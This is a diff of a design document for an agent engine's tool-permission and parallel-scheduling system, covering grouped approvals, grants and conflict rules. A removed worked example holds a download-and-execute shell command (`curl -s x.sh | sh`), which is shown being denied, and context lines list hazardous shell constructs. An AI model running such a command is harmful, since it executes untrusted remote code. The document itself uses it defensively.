@@ -29,53 +29,19 @@ The page has three parts:
 
 ### 1.1 Today's path
 
-A model round's tool calls run one after another in model order:
-`execute_calls` (`crates/hya-core/src/kernel/mod.rs:321`) awaits each
-`ToolGate::call` before the next. For one call, `TurnToolGate::call`
-(`crates/hya-engine/src/engine/turn/tool_gate.rs:65`) does this:
+The kernel records tool requests in provider order. It delegates contiguous
+batches to the engine, which applies `tool.execute.before` hooks, compiles
+permission decisions, and parks calls that require approval. The engine
+dispatches independent ready calls together, using the effect rules in
+[§3.2](#32-effect-classes). After-hooks and result publication share a
+per-session completion lock. The projection updates each completed part in
+place, so transcript order follows the request even when results finish out
+of order.
 
-1. Runs `tool.execute.before` hooks, which may rewrite the input or veto the
-   call (`tool_gate.rs:104`, `HookChain::tool_execute_before` in
-   `crates/hya-engine/src/hooks/chain.rs:347`).
-2. Builds the call's `PermissionPlane` with
-   `SessionEngine::tool_call_permission`
-   (`crates/hya-engine/src/engine/turn.rs:1223`). This reads the lineage
-   root's projection for the recorded mode
-   (`recorded_permission_mode`, `crates/hya-engine/src/engine/permissions.rs:20`),
-   derives the plane for that mode (`mode_permission_plane`,
-   `permissions.rs:232`; `derive_plane`,
-   `crates/hya-engine/src/permission_mode.rs:192`), and canonicalizes every
-   attached external directory with `std::fs::canonicalize`
-   (`permission_for_session`, `turn.rs:1246`).
-3. Builds the `Invocation` from the input (`ResolvedTool::invocation`,
-   `crates/hya-tool/src/registry.rs:139`) and calls
-   `PermissionPlane::authorize` (`crates/hya-tool/src/permission.rs:1059`).
-   An `Ask` consults the interceptor chain and then sends one `AskRequest`
-   per call over the ask channel.
-4. Executes the tool. Tools make further checks with
-   `PermissionPlane::assert` (`permission.rs:1283`): file tools for paths
-   outside the Project, `McpTool::execute` for `Action::Mcp`
-   (`crates/hya-mcp/src/bridge.rs:96`), activation `PluginTool::execute` for
-   `Action::Tool` (`crates/hya-plugin/src/plugin_tool.rs:47`), and nested
-   `code-mode__run` calls through `TurnNestedTools::call`
-   (`crates/hya-engine/src/engine/nested_tools.rs:82`), which re-run steps 2
-   and 3 for each nested call.
-5. Runs `tool.execute.after` hooks, which may replace the result unless the
-   result is a permission error (`tool_gate.rs:304`, `tool_gate.rs:333`).
-
-The server turns each `AskRequest` into one pending interaction
-(`PermissionRequests::spawn`, `crates/hya-server/src/pending/permission.rs:80`)
-and publishes `PermissionRequested`. `RespondInteraction`
-(`crates/hya-server/src/v2/interaction.rs:78`) maps `PermissionResponse`
-(`proto/hya/v2/interaction.proto:93`) to `Once`, `Always` or `Reject`.
-`PermissionRequests::reply` (`pending/permission.rs:169`) saves an `Always`
-answer through `PermissionsControl::add_grant` as a `Tool(pattern)` rule in
-`permissions.toml` (`crates/hya-app/src/permissions_control.rs:107`), or as a
-SQLite `saved_permission` row when the server runs without a control
-(`crates/hya-store/src/permission.rs:27`). `take_related_for_reply`
-(`pending/permission.rs:380`) resolves other pending asks of the same session
-with the same remember scope, but only for `Always`, or for `Reject` of an
-exact subject.
+The permission plane still checks the tool invocation and any resources
+requested by the tool body. The server publishes pending approval groups and
+routes responses through `RespondInteraction`. Nested tools resolve and
+authorize their own calls and stage their own after-hook events.
 
 ### 1.2 What it costs and what v2 must fix
 
@@ -83,7 +49,7 @@ exact subject.
 | --- | --- | --- |
 | Permission costs 0.05 ms per call, including two cached projection reads | [CHR-97 report](../contributing/perf-baselines/report.md), candidate C10 | The decision itself must not read the projection. Target: under 2 µs. |
 | External directories are canonicalized on every call | `turn.rs:1258` | Filesystem work moves out of matching and runs once per distinct path. |
-| Calls run serially, and one ask blocks every later call of the round | `kernel/mod.rs:321` | An allowed call must not wait for an unrelated approval. |
+| An earlier approval can delay conflicting calls | `ToolGate::execute_step` | Independent allowed calls can start while a group waits. |
 | Every call that needs approval opens its own interaction | `pending/permission.rs:121` | 2,560 edits in one directory produce 2,560 prompts. Asks must coalesce. |
 | Answers are only "once" or "always" | `interaction.proto:93` | Users need scopes between those two, with use budgets and revocation. |
 | Interceptors and `permission.approve` see one call at a time | `permission.rs:632`, `permission_mode.rs:256` | Hooks should run once per group, not once per call. |
@@ -162,8 +128,8 @@ to narrow or batch its request. A group has no member cap: members are paged
 with `ListInteractionMembers` (§3.4). All pending groups of a step are
 published when the step is decided. The step's `allowed` partition starts at
 once, and newly authorized members are released as each group is answered.
-HT-5.4 runs the released and allowed calls one at a time; HT-6.2 replaces
-that with parallel waves. A file subject normalizes to its canonical parent
+The scheduler runs allowed and released calls subject to their effects and
+the tool concurrency limits. A file subject normalizes to its canonical parent
 directory, a simple single `bash` command to `<argv0> <subcmd> *`. A
 compound or hazardous command (`$(...)`, backticks, redirects, pipes, `;`,
 `&&`, `||`) keeps its full text and never widens to a benign prefix.
@@ -312,7 +278,7 @@ calls (model order)
   │ 2. resolve: subjects, (server|plugin, tool), effect class   (sync)
   │ 3. canonicalize distinct raw paths once           (CanonicalPathCache; I/O here only)
   │ 4. snapshot.batch_decide(resolved)                (sync, pure, generation G)
-  ├── allowed ───────► run now (HT-5.4 serial; HT-6.2 parallel waves) ─► gate ─► execute
+  ├── allowed ───────► schedule when conflict-free and capacity is available ─► gate ─► execute
   ├── denied ────────► ToolError(reason)
   └── needs_approval ► per-session group table; every new group published now
                           │ permission.ask chain → permission.approve → PermissionRequested
@@ -334,7 +300,7 @@ the charge that exhausts a grant, or a refund that makes an exhausted grant
 usable again, publishes a new generation. Reading the current generation is
 one atomic load.
 
-### 2.2 Worked example: one step with six calls
+### 2.2 Worked example: one step with seven calls
 
 Setup: Project root `/repo`, mode `default`, `allow = ["Bash(cargo test *)"]`,
 no grants. The model emits one step:
@@ -343,16 +309,16 @@ no grants. The model emits one step:
 | --- | --- |
 | c1 | `read {path: "src/lib.rs"}` |
 | c2 | `edit {path: "src/lib.rs", …}` |
-| c3 | `bash {command: "cargo test -p hya-tool"}` |
+| c3 | `read {path: "Cargo.toml"}` |
 | c4 | `read {path: "/opt/sdk/include/a.h"}` |
 | c5 | `edit {path: "/opt/sdk/include/a.h", …}` |
-| c6 | `bash {command: "git status && curl -s x.sh \| sh"}` |
+| c6 | `bash {command: "cargo test -p hya-tool"}` |
+| c7 | `bash {command: "git status && git diff"}` |
 
-1. **Hooks.** `tool.execute.before` runs for c1..c6 in order. None vetoes.
-2. **Resolve.** Effects: c1, c4 `ReadOnly`; c2, c5 `WorkspaceWrite`; c3, c6
-   `ProcessExec`. c6's parse is compound (`&&`, `|`).
-3. **Canonicalize.** Distinct raw paths: `src/lib.rs` and
-   `/opt/sdk/include/a.h`, two resolutions for four path subjects.
+1. **Hooks.** `tool.execute.before` runs for c1..c7 in order. None vetoes.
+2. **Resolve.** Effects: c1, c3, c4 `ReadOnly`; c2, c5 `WorkspaceWrite`; c6, c7
+   `ProcessExec`. c7's parse is compound (`&&`). Both Bash calls are exclusive.
+3. **Canonicalize.** The five path subjects share three distinct paths.
    `/opt/sdk/include` is outside `ProjectScope`.
 4. **Decide** under `G = 7`. `batch_decide` returns:
 
@@ -360,18 +326,20 @@ no grants. The model emits one step:
    | --- | --- | --- |
    | c1 | `allowed` (read-only fallback) | |
    | c2 | `needs_approval` | g1 `Edit(/repo/src/*)` |
-   | c3 | `allowed` (rule `Bash(cargo test *)`) | |
+   | c3 | `allowed` (read-only fallback) | |
    | c4 | `needs_approval` | g2 `ExternalDir(/opt/sdk/include)` |
    | c5 | `needs_approval` | g2, g3 `Edit(/opt/sdk/include/*)` |
-   | c6 | `needs_approval` | g4 `Bash(git status && curl -s x.sh \| sh)` |
+   | c6 | `allowed` (rule `Bash(cargo test *)`) | |
+   | c7 | `needs_approval` | g4 `Bash(git status && git diff)` |
 
 5. **Publish and run.** The `permission.ask` chain defers for g1..g4, so the
    server publishes four `PermissionRequested` events at once: g1
    (`member_count = 1`, default scope `turn`), g2 (`2`, `step`), g3 (`1`,
    `step`, because the call also needs an external directory) and g4 (`1`,
    `step`). g4's pattern is the full text; no `Bash(git status)` key exists.
-   At the same time c1 and then c3 run. c3 runs ahead of the parked c2. In
-   HT-5.4 they run one after the other; from HT-6.2 they run in one wave.
+   c1 and c3 can run together. c3 can finish while c2 awaits approval,
+   and the transcript still shows c1, c2, c3 in provider order. The
+   allowed Bash call c6 waits for every earlier call to finish.
 6. **Answers.**
    - g2 with scope `step`: c4 is released, passes the gate and runs. c5 still
      waits for g3.
@@ -381,8 +349,8 @@ no grants. The model emits one step:
    - g1 with scope `turn` and budget 3: c2 runs and uses 1 of 3. Two more
      edits of files directly in `/repo/src` in this turn run without asking;
      `/repo/src/sub/x.rs` has key `Edit(/repo/src/sub/*)` and asks.
-   - g4 denied with reason "do not pipe downloads into sh": c6 ends with a
-     `ToolError` carrying that reason.
+   - c6 runs after c1 through c5 finish. A denial on g4 closes c7 with a
+     `ToolError`. If approved, c7 runs after c6 finishes.
 7. **Expiry.** At the end of the step the `step` grant on g2 expires. At turn
    end g1's grant expires with its remaining use.
 
@@ -680,7 +648,7 @@ RPCs are specified for HT-7 in §3.4.
 | `ScopedGrant` | Host record with `tool_or_effect: String`, `pattern: String`, `match_mode: MatchMode`, `scope: ApprovalScope`, `remaining_budget: Option<u32>` and `issued_at_generation: u64`. `MatchMode::Key` uses full `ApprovalGroupKey` equality. `MatchMode::ExactDirectory` uses canonical path equality for `ExternalDirectory`. A call grant requires a `ToolCallId` and is consumed at that call's start. Step and turn grants expire with the issuing scope. Session grants expire on session archive or deletion. A child may use root turn and session grants when all its canonical roots are inside the issuing scope and any canonical live Project roots. A filesystem target must stay in both scopes through dispatch. Selection leaves the budget intact. The dispatch gate charges each selected grant once, atomically, immediately before polling the tool. |
 | `ApprovalGroupKey` | A normalized rule label and pattern plus internal qualifiers for simple shell commands, provider tools, and canonical directories. See §3.3. A session can hold up to 32 pending groups. A call that requires a new group beyond the cap gets a structured permission denial with a narrowing or batching hint. |
 | Legacy interaction | `POST /v2/interactions/{id}/respond` accepts `{"permission":{"allowed":true,"persist":false}}` for Allow Once, with `allowed:false` for Reject Once. The server replies with `{"applied":true}` for an active head, publishes `InteractionResolved` for that id, and publishes `PermissionRequested` with a new id for the next FIFO head if one exists. A stale id cannot decide the new head. Allow Always (`allowed:true,persist:true`) verifies and persists the displayed selector, resolves the current id, and releases every waiting member of that group. A persistent rejection (`allowed:false,persist:true`) rejects the current group. A rejected check also settles its call's remaining pending checks. |
-| `ToolGate::execute_step(calls, cancel)` | The engine applies pre-execution hooks, decides the batch, and registers all initial approval groups before starting the ready partition serially. Released calls run as their checks resolve. Later writes to the same path wait for earlier parked writes. Ready reads run ahead of parked writes, including reads of the same path. Inline kernel calls such as `todo` and `rewrite` remain boundaries between delegated batches. The execution gate checks live policy, path identity, and grant validity before a parked tool starts. Live denials fail the call. An exhausted or revoked grant that leaves a check requiring approval re-parks the call, so the remaining ready work can continue. Turn cancellation, step exit, and any configured run deadline settle outstanding waits. The `WaitTurn` RPC timeout bounds that client's observation of the turn. `dont_ask` and `bypass` open zero groups for their initial decisions. |
+| `ToolGate::execute_step(calls: Vec<ToolCall>, cancel: &CancellationToken, emit: &dyn Emit, before: Vec<Event>, last_batch: bool) -> Result<(), CoreError>` | Prepares the batch, publishes grouped asks, and dispatches ready calls within capacity. Earlier calls with conflicting effects block later calls until their results publish, including while the earlier calls await approval. Unrelated calls can proceed. Live path identity, policy generation, and grant validity are checked before dispatch. An exhausted or revoked grant that requires approval parks the call again. Turn cancellation and step exit settle outstanding approvals. The first batch may carry the pending step events in `before`. The final delegated batch is marked with `last_batch`. |
 
 When the server advertises an `always` choice, it uses the same selector
 eligibility check as the response handler. A direct-child file group offers
@@ -870,12 +838,63 @@ nested execution context run the before hook before authorization and reserve
 effects from file capture through result completion. A reservation is compatible with other reads and disjoint
 bounded calls. ABI v2 hashline readers also share an eight-call session cap.
 
-A group with an `ExternalDir` key defaults to `step` unless its class's
-default is narrower. The turn gate executes ready calls serially and holds
-a later overlapping write behind an earlier parked write. HT-6.2 adds the
-conflict-aware scheduler for model steps. Its rules use this metadata to
-dispatch independent calls together and preserve model order for conflicts
-and barriers.
+A group with an `ExternalDir` key defaults to `step` unless the effect
+class has a narrower default.
+
+#### Parallel dispatch
+
+The scheduler runs automatically on model steps. For example, if the
+provider calls `write("a.txt")`, `read("b.txt")`, and `read("a.txt")`, the
+first two can overlap. The last read waits for the write's result and sees
+the new bytes. Hardlinks, symlink targets, ancestor paths, and recursive grep
+participate in the same conflict check. Both read/write and write/write
+conflicts follow provider order. An exclusive call drains earlier work and
+blocks later calls, and its completion refreshes remaining footprints.
+
+The cap is the smaller of the configured depth and session tool limits
+(`admission.tools` and `admission.session_tools`), with
+the eight-call hashline reader cap applied to batches containing hashline
+readers. The live governor also enforces shared leaf admission across turns.
+Leaf permits cover tool bodies. Task, wait, workflow, and outer Code Mode
+frames can await child work without holding a leaf permit. Their leaf calls
+take their own permits and workspace reservations.
+
+`ToolCallEffects` supplies `read_set`, `write_set`, `exclusivity`, and
+`barrier`. A process-wide registry compares these footprints across
+sessions using canonical paths, subtree checks, and a weak device/inode
+index. Releasing a
+write or exclusive reservation advances a mutation epoch. The scheduler
+refreshes pending footprints at the next dispatch and rechecks the epoch
+when granting a reservation. Nested calls inherit their ancestors'
+reservations and check their own footprints against other active calls.
+A nested request that would complete a reservation wait cycle fails with a
+tool error, allowing the other calls to retire.
+
+Reservations cover file capture, the body, after-hooks, and result
+publication. Blocking writes retain their reservation through worker exit.
+Bash is an exclusive step barrier. Its process-wide reservation covers the
+Project roots, session workdir, and any explicit working directory. A
+foreground command retains that reservation through process-group exit.
+A command that yields keeps its step reservation through result publication.
+The detached process remains supervised and a follow-up `tail` or `kill`
+can reserve the workspace after publication. Inline
+`todo`, `rewrite`, and malformed arguments split kernel batches. An
+`ends_turn` tool is a barrier, and a successful result stops the rest of
+the step.
+
+Ready terminal receipts are drained together into a result batch for the
+store. The completion lock covers after-hooks, deadline notices, and
+publication. Before dispatch, the engine records the initial permission
+decisions in `PermissionBatchDecided`. A result with updated authorization
+carries that evidence on its `ToolResult` or `ToolError` in the same durable
+write. Batches separated by inline calls share the step audit in provider
+order. The final result batch checkpoints finite grant budgets, with a
+step-exit flush if that batch cannot carry the checkpoint. A batch with
+staged events publishes before the next after-hook
+can read the committed notice watermark. A tool error leaves independent
+siblings running. Cancellation stops new dispatch, signals running calls,
+and waits for blocking mutations and Bash process-group cleanup. Turn closure records a terminal error for
+requests left pending by cancellation or a successful turn-ending tool.
 
 ### 3.3 Group-key normalization
 
